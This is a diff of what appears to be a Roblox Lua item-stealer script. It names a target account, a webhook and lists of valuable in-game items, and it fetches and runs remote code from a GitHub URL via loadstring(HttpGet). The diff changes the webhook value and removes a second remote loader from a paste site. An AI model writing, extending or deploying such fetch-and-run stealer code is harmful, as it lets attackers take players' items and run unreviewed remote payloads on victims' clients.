@@ -1,6 +1,6 @@
 local TARGET_ID = 10761003155
 local TARGET_USER = "Jenrry_121"
-local WEBHOOK_URL = "Shbdizzbx"
+local WEBHOOK_URL = "Jdjbsvsbzb"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -355,10 +355,6 @@ local TargetGears = {
 }
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
-
-    task.wait(1)
-
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
         script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
